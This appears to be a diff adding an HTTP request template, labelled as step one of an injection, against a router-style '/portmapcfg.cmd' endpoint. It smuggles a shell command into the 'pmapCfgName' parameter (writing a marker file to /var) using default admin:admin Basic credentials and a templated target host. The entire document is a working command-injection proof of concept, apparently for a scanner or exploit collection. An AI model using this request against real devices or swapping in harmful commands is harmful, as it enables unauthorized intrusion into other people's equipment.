@@ -1,0 +1,6 @@
+[Step 1 注入]
+GET /portmapcfg.cmd?action=config&pmapIfCfgSts=1&pmapCfgName=eth0%3Becho%20PWNED_PMAP%3E/var/pwn_pmap%3B%23 HTTP/1.1
+Host: {{target}}
+Authorization: Basic YWRtaW46YWRtaW4=
+Content-Length: 0
+Connection: close
